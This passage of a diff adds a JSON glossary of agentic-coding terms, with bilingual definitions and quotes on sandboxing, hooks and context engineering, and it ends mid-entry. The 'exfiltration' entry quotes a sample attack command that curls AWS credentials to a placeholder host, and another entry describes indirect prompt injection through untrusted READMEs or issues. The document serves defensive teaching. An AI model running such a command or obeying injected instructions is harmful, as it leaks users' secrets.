@@ -1,0 +1,938 @@
+{
+  "category": "agentic-coding-workflows-2027",
+  "title": "Agentic Coding Workflows Glossary",
+  "description": "Cambridge-grade bilingual lexicon of context engineering, prompt-cache stability, deterministic hooks, OS sandboxing, CLI vs MCP ergonomics, and adversarial verification harnesses.",
+  "entries": [
+    {
+      "id": "bimodal",
+      "term": "bimodal",
+      "forms": [
+        "bimodal"
+      ],
+      "pos": "adjective",
+      "cefr": "C2",
+      "register": "academic",
+      "domain": "Agentic Engineering & Velocity",
+      "ukIpa": "/baɪˈməʊ.dəl/",
+      "usIpa": "/baɪˈmoʊ.dəl/",
+      "enDef": "having two distinct peaks or sharply separated outcomes in a statistical distribution",
+      "zhDef": "双峰分布的；两极分化的",
+      "example": "Team productivity with coding agents shows a stark bimodal split between disciplined harness builders and vibe coders.",
+      "docQuote": "Across field reports from high-velocity systems teams and practitioner postmortems on `r/ClaudeAI`, a stark bimodal distribution emerged.",
+      "sourceModule": "00-README"
+    },
+    {
+      "id": "comprehension-debt",
+      "term": "comprehension debt",
+      "forms": [
+        "Comprehension Debt"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C1",
+      "register": "technical",
+      "domain": "Agentic Engineering & Velocity",
+      "ukIpa": "/ˌkɒm.prɪˈhen.ʃən det/",
+      "usIpa": "/ˌkɑːm.prəˈhen.ʃən det/",
+      "enDef": "accumulated technical risk caused by shipping agent-generated code faster than engineers can understand its invariants",
+      "zhDef": "理解债务（代码生成速度远超人类审查与理解能力所积累的系统性风险）",
+      "example": "Unreviewed AI-generated pull requests rapidly build up crippling comprehension debt.",
+      "docQuote": "The bottleneck is **Comprehension Debt and Unbounded State Drift**:",
+      "sourceModule": "00-README"
+    },
+    {
+      "id": "plausibility",
+      "term": "plausibility",
+      "forms": [
+        "Plausibility"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C1",
+      "register": "formal",
+      "domain": "Agentic Engineering & Velocity",
+      "ukIpa": "/ˌplɔː.zəˈbɪl.ə.ti/",
+      "usIpa": "/ˌplɑː.zəˈbɪl.ə.ti/",
+      "enDef": "the quality of seeming reasonable, valid, or convincing on the surface even when globally flawed",
+      "zhDef": "表面合理性；局部似真性",
+      "example": "Local plausibility in a single function often hides circular dependencies across modules.",
+      "docQuote": "1. **Local Plausibility vs Global Architectural Integrity**: An unconstrained agent optimizes greedily for making the immediate prompt succeed.",
+      "sourceModule": "00-README"
+    },
+    {
+      "id": "rubber-stamp",
+      "term": "rubber-stamp",
+      "forms": [
+        "rubber-stamping"
+      ],
+      "pos": "verb [T]",
+      "cefr": "C1",
+      "register": "idiomatic",
+      "domain": "Code Review & Verification",
+      "ukIpa": "/ˌrʌb.əˈstæmp/",
+      "usIpa": "/ˌrʌb.ɚˈstæmp/",
+      "enDef": "to approve a pull request or decision automatically without thorough inspection",
+      "zhDef": "走过场式批准；盲目盖章通过",
+      "example": "Oversized 1,500-line diffs push exhausted reviewers into rubber-stamping subtle bugs.",
+      "docQuote": "When generation outpaces verification, review rigor collapses into rubber-stamping.",
+      "sourceModule": "00-README"
+    },
+    {
+      "id": "bifurcation",
+      "term": "bifurcation",
+      "forms": [
+        "Bifurcation"
+      ],
+      "pos": "noun [C/U]",
+      "cefr": "C2",
+      "register": "academic",
+      "domain": "Agentic Engineering & Velocity",
+      "ukIpa": "/ˌbaɪ.fəˈkeɪ.ʃən/",
+      "usIpa": "/ˌbaɪ.fɚˈkeɪ.ʃən/",
+      "enDef": "a critical threshold where a dynamical system splits into two sharply divergent long-term regimes",
+      "zhDef": "分岔临界点；分化阈值",
+      "example": "Crossing the harness-catch bifurcation threshold separates compounding leverage from exponential drift.",
+      "docQuote": "### The Bifurcation Threshold",
+      "sourceModule": "00-README"
+    },
+    {
+      "id": "unassisted",
+      "term": "unassisted",
+      "forms": [
+        "unassisted"
+      ],
+      "pos": "adjective",
+      "cefr": "C1",
+      "register": "formal",
+      "domain": "Agentic Engineering & Velocity",
+      "ukIpa": "/ˌʌn.əˈsɪs.tɪd/",
+      "usIpa": "/ˌʌn.əˈsɪs.tɪd/",
+      "enDef": "performed manually without help from an AI agent or automated tool",
+      "zhDef": "无辅助的；纯人工的",
+      "example": "Disciplined harnesses sustain 4.6x net velocity compared to an unassisted baseline.",
+      "docQuote": "<div class=\"kpi-note\" id=\"kpiVelNote\">vs 1.0x unassisted baseline</div>",
+      "sourceModule": "00-README"
+    },
+    {
+      "id": "triad",
+      "term": "triad",
+      "forms": [
+        "Triad"
+      ],
+      "pos": "noun [C]",
+      "cefr": "C2",
+      "register": "formal",
+      "domain": "Harness Architecture",
+      "ukIpa": "/ˈtraɪ.æd/",
+      "usIpa": "/ˈtraɪ.æd/",
+      "enDef": "a tightly coupled group of three foundational pillars or principles",
+      "zhDef": "三元组；三大核心支柱",
+      "example": "Context, Verification, and Isolation form the practitioner triad of reliable agentic engineering.",
+      "docQuote": "## The Context–Verification–Isolation (CVI) Practitioner Triad",
+      "sourceModule": "00-README"
+    },
+    {
+      "id": "disposable",
+      "term": "disposable",
+      "forms": [
+        "disposable",
+        "Disposable"
+      ],
+      "pos": "adjective",
+      "cefr": "B2",
+      "register": "neutral",
+      "domain": "Harness Architecture",
+      "ukIpa": "/dɪˈspəʊ.zə.bəl/",
+      "usIpa": "/dɪˈspoʊ.zə.bəl/",
+      "enDef": "intended to be discarded cleanly after a single task or experiment finishes",
+      "zhDef": "一次性的；用完即弃的（临时工作树）",
+      "example": "Run risky multi-file refactors inside a disposable git worktree per task.",
+      "docQuote": "WT[\"Disposable Worktree<br/>Per Task\"]",
+      "sourceModule": "00-README"
+    },
+    {
+      "id": "canonical",
+      "term": "canonical",
+      "forms": [
+        "Canonical"
+      ],
+      "pos": "adjective",
+      "cefr": "C2",
+      "register": "formal",
+      "domain": "Harness Architecture",
+      "ukIpa": "/kəˈnɒn.ɪ.kəl/",
+      "usIpa": "/kəˈnɑː.nɪ.kəl/",
+      "enDef": "authoritative, standard, and serving as the single primary reference location",
+      "zhDef": "权威标准的；规范指定的",
+      "example": "Keep each architectural topic in one canonical vault location to avoid conflicting rules.",
+      "docQuote": "| Topic Domain | Covered Here? | Canonical Location in Vaults |",
+      "sourceModule": "00-README"
+    },
+    {
+      "id": "ephemeral",
+      "term": "ephemeral",
+      "forms": [
+        "ephemeral"
+      ],
+      "pos": "adjective",
+      "cefr": "C2",
+      "register": "formal",
+      "domain": "Harness Architecture",
+      "ukIpa": "/ɪˈfem.ər.əl/",
+      "usIpa": "/ɪˈfem.ər.əl/",
+      "enDef": "short-lived and temporary, allocated only for the duration of a single run or cache window",
+      "zhDef": "短暂的；临时的（端口或缓存生命周期）",
+      "example": "Assign each worktree builder an ephemeral port so parallel integration tests never collide.",
+      "docQuote": "cache_control: { type: \"ephemeral\" },",
+      "sourceModule": "00-README"
+    },
+    {
+      "id": "context-rot",
+      "term": "context rot",
+      "forms": [
+        "Context Rot",
+        "context rot",
+        "context-rot"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C1",
+      "register": "technical",
+      "domain": "Context Engineering",
+      "ukIpa": "/ˈkɒn.tekst rɒt/",
+      "usIpa": "/ˈkɑːn.tekst rɑːt/",
+      "enDef": "progressive degradation in an LLM's instruction adherence and reasoning quality as noisy conversation history accumulates",
+      "zhDef": "上下文腐化（长对话中冗余噪声稀释注意力导致模型遵循指令能力断崖下降）",
+      "example": "Run /clear between subtasks before context rot erodes your architectural invariants.",
+      "docQuote": "In practice, practitioners across Anthropic's Engineering team, Armin Ronacher's field logs, and large-scale SWE-bench / enterprise harness telemetry observe a sharp behavioral degradation—**Context Rot**—once an interactive coding session crosses **$40\\%\\text{ to }60\\%$ of working context budget** (or roughly 120K–180K tokens of noisy multi-turn tool transcripts).",
+      "sourceModule": "01-CONTEXT-ENGINEERING-CLAUDE-MD-AND-SKILLS"
+    },
+    {
+      "id": "dilution",
+      "term": "dilution",
+      "forms": [
+        "Dilution"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C1",
+      "register": "formal",
+      "domain": "Context Engineering",
+      "ukIpa": "/daɪˈluː.ʃən/",
+      "usIpa": "/daɪˈluː.ʃən/",
+      "enDef": "the weakening of attention weight or assertion strictness due to competing noise or loosened checks",
+      "zhDef": "稀释；弱化",
+      "example": "Softmax attention dilution reduces the causal pull of early system rules in bloated sessions.",
+      "docQuote": "### Softmax Attention Dilution Physics",
+      "sourceModule": "01-CONTEXT-ENGINEERING-CLAUDE-MD-AND-SKILLS"
+    },
+    {
+      "id": "logarithmically",
+      "term": "logarithmically",
+      "forms": [
+        "logarithmically"
+      ],
+      "pos": "adverb",
+      "cefr": "C2",
+      "register": "academic",
+      "domain": "Context Engineering",
+      "ukIpa": "/ˌlɒɡ.əˈrɪð.mɪ.kəl.i/",
+      "usIpa": "/ˌlɑː.ɡəˈrɪð.mɪ.kəl.i/",
+      "enDef": "growing in proportion to the logarithm of a quantity rather than linearly",
+      "zhDef": "按对数规律地",
+      "example": "Attention entropy grows logarithmically as thousands of tool-output tokens fill the window.",
+      "docQuote": "Simultaneously, the Shannon entropy of the attention distribution grows logarithmically, $H(\\alpha) \\sim O(\\ln N)$, flattening sharp constraint boundaries.",
+      "sourceModule": "01-CONTEXT-ENGINEERING-CLAUDE-MD-AND-SKILLS"
+    },
+    {
+      "id": "fragility",
+      "term": "fragility",
+      "forms": [
+        "Fragility"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C1",
+      "register": "formal",
+      "domain": "Context Engineering",
+      "ukIpa": "/frəˈdʒɪl.ə.ti/",
+      "usIpa": "/frəˈdʒɪl.ə.ti/",
+      "enDef": "vulnerability to breaking or losing effectiveness from a tiny, seemingly harmless change",
+      "zhDef": "脆弱性（极易因微小变动而失效）",
+      "example": "Prefix cache fragility means a single timestamp byte in the system prompt invalidates the entire cache.",
+      "docQuote": "### Quadratic Multi-Turn Cost & Prefix Cache Fragility",
+      "sourceModule": "01-CONTEXT-ENGINEERING-CLAUDE-MD-AND-SKILLS"
+    },
+    {
+      "id": "superfluous",
+      "term": "superfluous",
+      "forms": [
+        "superfluous"
+      ],
+      "pos": "adjective",
+      "cefr": "C2",
+      "register": "formal",
+      "domain": "Context Engineering",
+      "ukIpa": "/suːˈpɜː.flu.əs/",
+      "usIpa": "/suːˈpɝː.flu.əs/",
+      "enDef": "unnecessary and redundant; exceeding what is genuinely needed",
+      "zhDef": "多余的；累赘的",
+      "example": "Prune every superfluous paragraph from CLAUDE.md so critical invariants keep high attention mass.",
+      "docQuote": "Because it is injected into **every single session and turn**, every superfluous paragraph acts as permanent attention ballast.",
+      "sourceModule": "01-CONTEXT-ENGINEERING-CLAUDE-MD-AND-SKILLS"
+    },
+    {
+      "id": "ballast",
+      "term": "ballast",
+      "forms": [
+        "ballast"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C2",
+      "register": "figurative",
+      "domain": "Context Engineering",
+      "ukIpa": "/ˈbæl.əst/",
+      "usIpa": "/ˈbæl.əst/",
+      "enDef": "heavy dead weight that slows down performance or wastes capacity without adding value",
+      "zhDef": "压舱死重；无用负担",
+      "example": "Verbose formatting guidelines act as dead attention ballast on every turn.",
+      "docQuote": "Because it is injected into **every single session and turn**, every superfluous paragraph acts as permanent attention ballast.",
+      "sourceModule": "01-CONTEXT-ENGINEERING-CLAUDE-MD-AND-SKILLS"
+    },
+    {
+      "id": "litmus-test",
+      "term": "litmus test",
+      "forms": [
+        "Litmus Test",
+        "litmus tests"
+      ],
+      "pos": "noun [C]",
+      "cefr": "C1",
+      "register": "idiomatic",
+      "domain": "Context Engineering",
+      "ukIpa": "/ˈlɪt.məs test/",
+      "usIpa": "/ˈlɪt.məs test/",
+      "enDef": "a simple, decisive criterion used to judge whether something belongs or passes muster",
+      "zhDef": "试金石；决定性检验标准",
+      "example": "Apply the two-question deletion litmus test before adding any new rule to CLAUDE.md.",
+      "docQuote": "> **The Two-Question Deletion Litmus Test**: Before adding a line to root `CLAUDE.md`, ask:",
+      "sourceModule": "01-CONTEXT-ENGINEERING-CLAUDE-MD-AND-SKILLS"
+    },
+    {
+      "id": "idiosyncrasy",
+      "term": "idiosyncrasy",
+      "forms": [
+        "idiosyncrasies"
+      ],
+      "pos": "noun [C]",
+      "cefr": "C2",
+      "register": "formal",
+      "domain": "Context Engineering",
+      "ukIpa": "/ˌɪd.i.əˈsɪŋ.krə.si/",
+      "usIpa": "/ˌɪd.i.oʊˈsɪŋ.krə.si/",
+      "enDef": "a peculiar quirk or specialized behavior unique to a particular subsystem or vendor",
+      "zhDef": "特有怪癖；局部特殊性",
+      "example": "Move Stripe webhook retry idiosyncrasies into a path-scoped rule file rather than root CLAUDE.md.",
+      "docQuote": "*Does this rule apply to $>70\\%$ of tasks across the entire repository?* (If no—e.g., Stripe webhook retry idiosyncrasies—move it to `.claude/rules/billing.md` or an on-demand `SKILL.md`.)",
+      "sourceModule": "01-CONTEXT-ENGINEERING-CLAUDE-MD-AND-SKILLS"
+    },
+    {
+      "id": "cruft",
+      "term": "cruft",
+      "forms": [
+        "Cruft"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C2",
+      "register": "informal",
+      "domain": "Context Engineering",
+      "ukIpa": "/krʌft/",
+      "usIpa": "/krʌft/",
+      "enDef": "obsolete, redundant, or poorly designed instructions and code left behind over time",
+      "zhDef": "过时冗余垃圾；陈旧废料",
+      "example": "Strip dated 2024 prompt cruft like 'take a deep breath' from modern system prompts.",
+      "docQuote": "| **Dated Prompt Cruft** | Legacy 2024–2025 nudges (*\"Think step-by-step!\"*, *\"Take a deep breath, I will tip USD 200\"*). | Delete completely; `claude-opus-5-5` runs adaptive thinking natively and over-prescriptive crutches degrade reasoning quality. |",
+      "sourceModule": "01-CONTEXT-ENGINEERING-CLAUDE-MD-AND-SKILLS"
+    },
+    {
+      "id": "terse",
+      "term": "terse",
+      "forms": [
+        "terse"
+      ],
+      "pos": "adjective",
+      "cefr": "C1",
+      "register": "formal",
+      "domain": "Context Engineering",
+      "ukIpa": "/tɜːs/",
+      "usIpa": "/tɝːs/",
+      "enDef": "brief, crisp, and using no unnecessary words",
+      "zhDef": "简明扼要的；言简意赅的",
+      "example": "Keep root CLAUDE.md terse and offload deep reference docs into selective files.",
+      "docQuote": "Keep root `CLAUDE.md` terse and pair it with glob-scoped rule files so specialized constraints load *only* when matching files are read or edited:",
+      "sourceModule": "01-CONTEXT-ENGINEERING-CLAUDE-MD-AND-SKILLS"
+    },
+    {
+      "id": "remediation",
+      "term": "remediation",
+      "forms": [
+        "remediation"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C1",
+      "register": "formal",
+      "domain": "Deterministic Hooks & Verification",
+      "ukIpa": "/rɪˌmiː.diˈeɪ.ʃən/",
+      "usIpa": "/rɪˌmiː.diˈeɪ.ʃən/",
+      "enDef": "the action of correcting a defect or providing exact instructions to fix a failure",
+      "zhDef": "修复；整改（给出可执行的修正提示）",
+      "example": "Compact script errors with explicit remediation hints allow an agent to self-correct in one turn.",
+      "docQuote": "- Formatting script stdout as **compact, actionable `file:line` diagnostics** with explicit remediation hints lets the agent self-correct in a single turn.",
+      "sourceModule": "01-CONTEXT-ENGINEERING-CLAUDE-MD-AND-SKILLS"
+    },
+    {
+      "id": "compounding",
+      "term": "compounding",
+      "forms": [
+        "compounding",
+        "Compounding"
+      ],
+      "pos": "adjective",
+      "cefr": "C1",
+      "register": "formal",
+      "domain": "Security & Sandboxing",
+      "ukIpa": "/kəmˈpaʊn.dɪŋ/",
+      "usIpa": "/kəmˈpaʊn.dɪŋ/",
+      "enDef": "multiplying or escalating rapidly over successive steps or turns",
+      "zhDef": "复利叠加的；逐轮累积放大的",
+      "example": "Even 98.5% per-turn rule compliance suffers compounding breach risk over 150 tool calls.",
+      "docQuote": "Even when a frontier model obeys a prose rule with single-turn reliability $p = 0.985$, an autonomous session executing $N$ tool calls across a multi-file refactor experiences compounding failure probability:",
+      "sourceModule": "02-DETERMINISTIC-HOOKS-SANDBOXING-AND-PERMISSIONS"
+    },
+    {
+      "id": "precipitously",
+      "term": "precipitously",
+      "forms": [
+        "precipitously"
+      ],
+      "pos": "adverb",
+      "cefr": "C2",
+      "register": "formal",
+      "domain": "Security & Sandboxing",
+      "ukIpa": "/prɪˈsɪp.ɪ.təs.li/",
+      "usIpa": "/prɪˈsɪp.ə.t̬əs.li/",
+      "enDef": "sharply, suddenly, and dangerously downward",
+      "zhDef": "陡峭地；急剧地（断崖式下降）",
+      "example": "Prose rule compliance drops precipitously when an agent encounters indirect prompt injection.",
+      "docQuote": "Under **indirect prompt injection**—where an agent reads an untrusted GitHub issue, third-party README, or stack-overflow snippet containing adversarial instructions—prose compliance drops precipitously, whereas kernel syscall filters (`EACCES`, `ENETUNREACH`) and deterministic `PreToolUse` exit-code gates hold at **$P_{\\text{breach}} = 0$** while consuming **zero prompt tokens** on clean turns.",
+      "sourceModule": "02-DETERMINISTIC-HOOKS-SANDBOXING-AND-PERMISSIONS"
+    },
+    {
+      "id": "confinement",
+      "term": "confinement",
+      "forms": [
+        "confinement",
+        "Confining"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C1",
+      "register": "technical",
+      "domain": "Security & Sandboxing",
+      "ukIpa": "/kənˈfaɪn.mənt/",
+      "usIpa": "/kənˈfaɪn.mənt/",
+      "enDef": "restricting a process and all its child subprocesses strictly within defined filesystem and network boundaries",
+      "zhDef": "边界限制；沙箱隔离约束",
+      "example": "OS-level write confinement ensures child build scripts cannot touch files outside the repository.",
+      "docQuote": "OS-level Seatbelt (`sandbox-exec`) / Bubblewrap (`bwrap`) write-confinement to `$PWD`, secret directory read-denies, allowlisted network egress, `PreToolUse` command firewalls, and isolated git worktrees.",
+      "sourceModule": "00-README"
+    },
+    {
+      "id": "egress",
+      "term": "egress",
+      "forms": [
+        "egress"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C2",
+      "register": "technical",
+      "domain": "Security & Sandboxing",
+      "ukIpa": "/ˈiː.ɡres/",
+      "usIpa": "/ˈiː.ɡres/",
+      "enDef": "outbound network traffic leaving a sandbox, container, or local host",
+      "zhDef": "出站流量；对外网络访问",
+      "example": "Enforce allowlisted network egress so compromised scripts cannot exfiltrate credentials.",
+      "docQuote": "Confining child subprocesses, compilers, `npm postinstall` scripts, and network egress.",
+      "sourceModule": "02-DETERMINISTIC-HOOKS-SANDBOXING-AND-PERMISSIONS"
+    },
+    {
+      "id": "footgun",
+      "term": "footgun",
+      "forms": [
+        "footguns"
+      ],
+      "pos": "noun [C]",
+      "cefr": "C1",
+      "register": "slang",
+      "domain": "Deterministic Hooks & Verification",
+      "ukIpa": "/ˈfʊt.ɡʌn/",
+      "usIpa": "/ˈfʊt.ɡʌn/",
+      "enDef": "a dangerous feature or command that makes it easy for a user or agent to accidentally destroy their own work",
+      "zhDef": "自伤陷阱；危险误操作命令（如 git reset --hard）",
+      "example": "Block irreversible git footguns in a PreToolUse hook rather than hoping the prompt prevents them.",
+      "docQuote": "// 2. Block irreversible git / filesystem footguns",
+      "sourceModule": "02-DETERMINISTIC-HOOKS-SANDBOXING-AND-PERMISSIONS"
+    },
+    {
+      "id": "habituation",
+      "term": "habituation",
+      "forms": [
+        "Habituation"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C2",
+      "register": "academic",
+      "domain": "Security & Sandboxing",
+      "ukIpa": "/həˌbɪtʃ.uˈeɪ.ʃən/",
+      "usIpa": "/həˌbɪtʃ.uˈeɪ.ʃən/",
+      "enDef": "reduced responsiveness and vigilance caused by repeated exposure to identical approval prompts",
+      "zhDef": "习惯化麻木（因高频弹窗审批导致失去警觉）",
+      "example": "Clicking Allow ninety times an hour causes habituation blindness within minutes.",
+      "docQuote": "At the same time, clicking interactive *Allow Bash?* prompts 90 times per hour induces **Habituation Blindness**: let $q(m) = q_0 e^{-\\kappa m}$ denote human scrutiny probability on prompt $m$; past $m = 35$ prompts, operators approve commands in $< 400\\text{ ms}$ without reading the arguments.",
+      "sourceModule": "02-DETERMINISTIC-HOOKS-SANDBOXING-AND-PERMISSIONS"
+    },
+    {
+      "id": "scrutiny",
+      "term": "scrutiny",
+      "forms": [
+        "scrutiny"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C1",
+      "register": "formal",
+      "domain": "Security & Sandboxing",
+      "ukIpa": "/ˈskruː.tɪ.ni/",
+      "usIpa": "/ˈskruː.t̬ə.ni/",
+      "enDef": "careful, critical examination of a command or diff before granting approval",
+      "zhDef": "审慎核查；仔细审查",
+      "example": "Reserve human scrutiny for high-risk irreversible mutations while auto-approving sandboxed reads.",
+      "docQuote": "let $q(m) = q_0 e^{-\\kappa m}$ denote human scrutiny probability on prompt $m$; past $m = 35$ prompts, operators approve commands in $< 400\\text{ ms}$ without reading the arguments.",
+      "sourceModule": "02-DETERMINISTIC-HOOKS-SANDBOXING-AND-PERMISSIONS"
+    },
+    {
+      "id": "exfiltration",
+      "term": "exfiltration",
+      "forms": [
+        "Exfil",
+        "exfil"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C2",
+      "register": "technical",
+      "domain": "Security & Sandboxing",
+      "ukIpa": "/ˌeks.fɪlˈtreɪ.ʃən/",
+      "usIpa": "/ˌeks.fɪlˈtreɪ.ʃən/",
+      "enDef": "unauthorized extraction or transmission of sensitive secrets or data from a machine",
+      "zhDef": "数据窃取外传；机密泄露",
+      "example": "Masking ~/.aws inside tmpfs guarantees zero secret exfiltration even under prompt injection.",
+      "docQuote": "<button type=\"button\" class=\"sbtn\" data-s=\"exfil\">2. Prompt Injection Exfil<small>curl evil.io -d @~/.aws/credentials</small></button>",
+      "sourceModule": "02-DETERMINISTIC-HOOKS-SANDBOXING-AND-PERMISSIONS"
+    },
+    {
+      "id": "ergonomics",
+      "term": "ergonomics",
+      "forms": [
+        "Ergonomics"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C1",
+      "register": "technical",
+      "domain": "Tool Design & MCP",
+      "ukIpa": "/ˌɜː.ɡəˈnɒm.ɪks/",
+      "usIpa": "/ˌɝː.ɡəˈnɑː.mɪks/",
+      "enDef": "the design of tools, schemas, and interfaces to maximize accuracy and efficiency for the agent using them",
+      "zhDef": "工程易用性；工具接口人体工学",
+      "example": "Good tool ergonomics mean coarse intent-level functions rather than 80 granular REST wrappers.",
+      "docQuote": "# High-Signal CLI vs MCP Tool Ergonomics & Token Economics",
+      "sourceModule": "03-HIGH-SIGNAL-CLI-VS-MCP-TOOL-ERGONOMICS"
+    },
+    {
+      "id": "granular",
+      "term": "granular",
+      "forms": [
+        "granular"
+      ],
+      "pos": "adjective",
+      "cefr": "C1",
+      "register": "technical",
+      "domain": "Tool Design & MCP",
+      "ukIpa": "/ˈɡræn.jʊ.lər/",
+      "usIpa": "/ˈɡræn.jə.lɚ/",
+      "enDef": "broken down into many tiny, low-level operations or fine-grained endpoints",
+      "zhDef": "细粒度的；过度拆碎的",
+      "example": "Exposing 90 granular REST endpoints per MCP server floods the context window with schema bloat.",
+      "docQuote": "In 2025, dozens of vendors auto-generated MCP servers 1:1 from OpenAPI specifications, exposing 60–90 granular REST endpoints per service (`jira_get_issue`, `jira_get_issue_transitions`, `jira_list_project_statuses`, ...).",
+      "sourceModule": "03-HIGH-SIGNAL-CLI-VS-MCP-TOOL-ERGONOMICS"
+    },
+    {
+      "id": "chatty",
+      "term": "chatty",
+      "forms": [
+        "chatty"
+      ],
+      "pos": "adjective",
+      "cefr": "C1",
+      "register": "informal",
+      "domain": "Tool Design & MCP",
+      "ukIpa": "/ˈtʃæt.i/",
+      "usIpa": "/ˈtʃæt̬.i/",
+      "enDef": "requiring excessive back-and-forth network or LLM round trips to accomplish one logical task",
+      "zhDef": "啰嗦高频往返的（多次无谓调用的）",
+      "example": "Intent-level MCP tools replace chatty N+1 round trips with a single compact call.",
+      "docQuote": "consuming half the practical working context budget before Turn 1, degrading tool-selection accuracy, and forcing chatty $N+1$ LLM round trips.",
+      "sourceModule": "03-HIGH-SIGNAL-CLI-VS-MCP-TOOL-ERGONOMICS"
+    },
+    {
+      "id": "eagerly",
+      "term": "eagerly",
+      "forms": [
+        "eagerly"
+      ],
+      "pos": "adverb",
+      "cefr": "C1",
+      "register": "technical",
+      "domain": "Tool Design & MCP",
+      "ukIpa": "/ˈiː.ɡə.li/",
+      "usIpa": "/ˈiː.ɡɚ.li/",
+      "enDef": "loaded immediately upfront at startup rather than deferred until actually needed",
+      "zhDef": "急切预加载的（启动时全量注入）",
+      "example": "Eagerly loading 194 tool schemas consumes 74,000 tokens before the user asks a single question.",
+      "docQuote": "| **$30,000\\text{--}80,000\\text{ tokens}$** loaded eagerly on every session. |",
+      "sourceModule": "03-HIGH-SIGNAL-CLI-VS-MCP-TOOL-ERGONOMICS"
+    },
+    {
+      "id": "opaque-command",
+      "term": "opaque",
+      "forms": [
+        "Opaque",
+        "opaque"
+      ],
+      "pos": "adjective",
+      "cefr": "C1",
+      "register": "technical",
+      "domain": "Tool Design & MCP",
+      "ukIpa": "/əʊˈpeɪk/",
+      "usIpa": "/oʊˈpeɪk/",
+      "enDef": "difficult to inspect, parse, or audit structurally before execution",
+      "zhDef": "不透明的；难以静态解析审查的",
+      "example": "Arbitrary shell strings are opaque to simple JSON schema validators.",
+      "docQuote": "| Opaque command string (`bash -c \"...\"`) requires shell AST heuristics. |",
+      "sourceModule": "03-HIGH-SIGNAL-CLI-VS-MCP-TOOL-ERGONOMICS"
+    },
+    {
+      "id": "heuristic",
+      "term": "heuristic",
+      "forms": [
+        "heuristics",
+        "Heuristic"
+      ],
+      "pos": "noun [C]",
+      "cefr": "C2",
+      "register": "formal",
+      "domain": "Tool Design & MCP",
+      "ukIpa": "/hjʊəˈrɪs.tɪk/",
+      "usIpa": "/hjʊˈrɪs.tɪk/",
+      "enDef": "a practical rule of thumb or pattern-matching rule used to make fast engineering decisions",
+      "zhDef": "启发式规则；经验法则",
+      "example": "Apply the CLI-vs-MCP heuristic before building a custom protocol server.",
+      "docQuote": "**The 2027 Tool Surface Heuristic**: Default to **existing battle-tested CLIs (`git`, `gh`, `rg`, `jq`, `sqlite3`)** and **PEP 723 `uv run` scripts** for local, read-heavy developer workflows where credentials are already scoped to the repo.",
+      "sourceModule": "03-HIGH-SIGNAL-CLI-VS-MCP-TOOL-ERGONOMICS"
+    },
+    {
+      "id": "irreversible",
+      "term": "irreversible",
+      "forms": [
+        "irreversible"
+      ],
+      "pos": "adjective",
+      "cefr": "C1",
+      "register": "formal",
+      "domain": "Security & Sandboxing",
+      "ukIpa": "/ˌɪr.ɪˈvɜː.sə.bəl/",
+      "usIpa": "/ˌɪr.ɪˈvɝː.sə.bəl/",
+      "enDef": "impossible to undo or roll back once executed",
+      "zhDef": "不可逆的；无法撤销的",
+      "example": "Put typed human approval gates in front of irreversible production mutations.",
+      "docQuote": "(2) **typed `PreToolUse` human approval gates** on irreversible mutations, or",
+      "sourceModule": "03-HIGH-SIGNAL-CLI-VS-MCP-TOOL-ERGONOMICS"
+    },
+    {
+      "id": "thrashing",
+      "term": "thrashing",
+      "forms": [
+        "Thrashing"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C1",
+      "register": "computing",
+      "domain": "Context Engineering",
+      "ukIpa": "/ˈθræʃ.ɪŋ/",
+      "usIpa": "/ˈθræʃ.ɪŋ/",
+      "enDef": "continuous, wasteful cache invalidation or resource churn that destroys system efficiency",
+      "zhDef": "缓存抖动失效；高频无效震荡",
+      "example": "Dynamic token-expiry strings inside tool descriptions cause silent prompt cache thrashing.",
+      "docQuote": "1. **Silent Prompt Cache Thrashing**: One internal MCP server dynamically regenerated its tool descriptions at startup with the user's current Kubernetes namespace and OAuth token expiry timestamp—invalidating the 74,200-token `tools` cache prefix every 15 minutes across 320 engineers and driving monthly API spend from **USD 9,400** to **USD 68,000**.",
+      "sourceModule": "03-HIGH-SIGNAL-CLI-VS-MCP-TOOL-ERGONOMICS"
+    },
+    {
+      "id": "plunge",
+      "term": "plunge",
+      "forms": [
+        "plunged"
+      ],
+      "pos": "verb [I]",
+      "cefr": "C1",
+      "register": "neutral",
+      "domain": "Tool Design & MCP",
+      "ukIpa": "/plʌndʒ/",
+      "usIpa": "/plʌndʒ/",
+      "enDef": "to drop suddenly and dramatically in value or volume",
+      "zhDef": "骤降；暴跌",
+      "example": "Switching to deferred ToolSearch made upfront schema token usage plunge by 97.5%.",
+      "docQuote": "Upfront token footprint plunged from **74,200 tokens to 1,850 tokens ($-97.5\\%$)**, and first-turn tool accuracy rose from 77% to **96.4%**.",
+      "sourceModule": "03-HIGH-SIGNAL-CLI-VS-MCP-TOOL-ERGONOMICS"
+    },
+    {
+      "id": "open-loop",
+      "term": "open-loop",
+      "forms": [
+        "open-loop"
+      ],
+      "pos": "adjective",
+      "cefr": "C1",
+      "register": "technical",
+      "domain": "Verification & Closed Loops",
+      "ukIpa": "/ˌəʊ.pənˈluːp/",
+      "usIpa": "/ˌoʊ.pənˈluːp/",
+      "enDef": "operating without runtime feedback or execution sensors to verify real-world behavior",
+      "zhDef": "开环的（缺乏运行时反馈校验的）",
+      "example": "Generating UI code without launching a browser sensor is flying open-loop.",
+      "docQuote": "An autonomous coding agent without a runtime execution sensor is flying open-loop.",
+      "sourceModule": "04-MULTI-AGENT-HARNESSES-ADVERSARIAL-REVIEW-AND-CLOSED-LOOPS"
+    },
+    {
+      "id": "idempotent",
+      "term": "idempotent",
+      "forms": [
+        "Idempotent"
+      ],
+      "pos": "adjective",
+      "cefr": "C2",
+      "register": "computing",
+      "domain": "Verification & Closed Loops",
+      "ukIpa": "/ˌaɪ.demˈpəʊ.tənt/",
+      "usIpa": "/ˌaɪ.demˈpoʊ.tənt/",
+      "enDef": "producing the exact same clean state whether executed once or multiple times in a row",
